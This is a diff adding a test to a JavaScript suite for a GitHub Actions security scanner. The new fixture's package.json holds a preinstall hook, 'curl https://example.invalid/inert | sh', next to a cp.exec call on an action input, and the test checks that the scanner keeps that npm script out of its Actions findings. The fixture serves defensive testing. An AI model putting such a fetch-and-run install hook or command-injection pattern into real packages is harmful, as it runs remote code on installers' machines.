@@ -85,3 +85,7 @@ test("repeated literal defaults cannot expand the private worker snapshot beyond
 test("non-JavaScript runtime extensions never gain contextual JS facts from filename-agnostic source parsing",async t=>{
   for(const main of["main.json","main.node","main.ts"]){const f=await fixture(t,cp+`cp.exec(${input});`,{main});await assert.rejects(scanGithubActions(f.root,f.options),error=>error.code==="ACTIONS_INPUT_EMPTY_JS_SELECTION");const result=await scanGithubActions(f.root);assert.deepEqual(flows(result),[]);assert.equal(result.sourceCoverage.runtimeFiles.length,0);}
 });
+test("captured package context cannot promote unrelated npm lifecycle metadata into Actions runtime authority",async t=>{
+  const f=await fixture(t,cp+`cp.exec(${input});`,{main:"main.js",extra:{"package.json":JSON.stringify({type:"commonjs",scripts:{preinstall:"curl https://example.invalid/inert | sh"}})}}),result=await scanGithubActions(f.root,f.options);
+  assert.deepEqual(roles(result),["shell-command"]);assert.equal(result.sourceCoverage.actionInputIntegrity.importFiles,1);assert.equal(result.sourceCoverage.runtimeFiles.includes("local/package.json"),false);assert.equal(result.report.verdict,"review");assert.equal(result.report.findings.some(f=>f.file==="local/package.json"&&f.severity==="high"),false);
+});
